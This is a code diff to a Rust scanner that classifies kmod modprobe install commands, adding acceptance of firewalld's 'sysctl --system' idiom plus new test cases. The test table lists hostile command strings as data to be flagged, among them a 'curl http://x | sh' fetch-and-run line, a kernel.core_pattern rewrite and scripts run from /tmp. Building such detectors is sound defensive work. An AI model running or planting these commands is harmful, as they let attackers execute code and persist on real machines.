@@ -539,7 +539,7 @@ fn word(s: &str) -> (&str, &str) {
 /// kmod runs install and remove commands with /bin/sh. Commands that only fail, succeed, or
 /// use the module tools (modprobe, rmmod, lsmod, with grep and xargs to glue them) are the
 /// usual idioms: /bin/false blocks, and Ubuntu's iwlwifi.conf unloads the Intel Wi-Fi drivers
-/// with `lsmod | grep | xargs rmmod`. Anything else runs a program of someone's choice.
+/// with `lsmod | grep | xargs rmmod`; firewalld has `sysctl --system` follow its module. Anything else runs a program of someone's choice.
 pub fn classify(cmd: &str) -> Verdict {
     let c = cmd.trim().replace("$CMDLINE_OPTS", "");
     // Command substitution, variables (other than $CMDLINE_OPTS, which modprobe fills in with the
@@ -574,6 +574,9 @@ pub fn classify(cmd: &str) -> Verdict {
             // chain of module tools; anything else runs a program.
             "false" | "true" | ":" | "echo" | "logger" | "grep" | "egrep" | "lsmod" => {}
             "modprobe" | "rmmod" if !odd_config => tools = true,
+            // puts the module's settings from sysctl.d in place once it is loaded, as firewalld's own
+            // file does (firewalld-sysctls.conf); a file named to it, or a value, is something else
+            "sysctl" if args.contains(&"--system") && args.iter().enumerate().all(|(i, a)| matches!(*a, "--system" | "--quiet" | "-q" | "--pattern" | "-r") || i > 0 && matches!(args[i - 1], "--pattern" | "-r")) => tools = true,
             _ => return Verdict::Runs,
         }
     }
@@ -1738,6 +1741,10 @@ mod tests {
             ("/bin/true # hardening", Verdict::Blocks), // sh treats # as a comment
             ("/sbin/modprobe --ignore-install snd-pcm && /sbin/modprobe snd-seq", Verdict::Chains),
             ("/sbin/modprobe --ignore-install foo $CMDLINE_OPTS", Verdict::Chains),
+            // firewalld's firewalld-sysctls.conf (1.3.4 on AlmaLinux 9, 2.4 on Fedora 44), an ALERT on each of them
+            ("/sbin/modprobe --ignore-install nf_conntrack $CMDLINE_OPTS && /usr/sbin/sysctl --quiet --pattern 'net[.]netfilter[.]nf_conntrack.*' --system", Verdict::Chains),
+            ("/sbin/modprobe --ignore-install foo && /usr/sbin/sysctl -w kernel.core_pattern=x", Verdict::Runs),
+            ("/usr/sbin/sysctl --system -p /tmp/x", Verdict::Runs),
             ("/usr/bin/logger blocked usb-storage; /bin/false", Verdict::Blocks),
             ("/tmp/.x/run.sh", Verdict::Runs),
             ("/bin/sh -c 'curl http://x | sh'", Verdict::Runs),
